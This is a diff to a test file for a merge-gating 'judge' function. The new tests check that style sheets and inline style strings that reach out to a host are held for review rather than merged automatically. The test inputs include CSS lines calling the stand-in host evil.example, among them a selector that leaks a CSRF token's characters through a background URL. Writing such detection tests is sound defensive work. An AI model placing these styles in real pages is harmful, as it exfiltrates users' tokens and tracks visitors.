@@ -411,10 +411,27 @@ describe("judge", () => {
 		expect(judge(facts, true)).toEqual(wait("paths"));
 	});
 
-	it("lets a style sheet through", () => {
+	it.each([
+		"background: url(//evil.example/beacon.png);",
+		"@font-face{src:url(//evil.example/f.woff2);}",
+		'input[name=csrf][value^="a"]{background:url(//evil.example/a)}',
+	])("waits on paths for a style sheet, however it reaches out: %s", (line) => {
 		const facts = passing();
-		facts.files[0] = file("apps/web/app/globals.css");
-		expect(judge(facts, true)).toEqual({ decision: "merge" });
+		facts.files[0] = file("apps/web/app/globals.css", {
+			patch: `@@ -0,0 +1 @@\n+${line}`,
+		});
+		expect(judge(facts, true)).toEqual(wait("paths"));
+	});
+
+	it.each([
+		'const a = { style: { background: "url(//evil.example/a)" } };',
+		"const a = `URL (x)`;",
+	])("waits on hosts for a style string that reaches out: %s", (line) => {
+		const facts = passing();
+		facts.files[0] = file("apps/web/app/tips/page.tsx", {
+			patch: `@@ -0,0 +1 @@\n+${line}`,
+		});
+		expect(judge(facts, true)).toEqual(wait("hosts"));
 	});
 
 	it("waits on a chain that hides an import in a comment", () => {
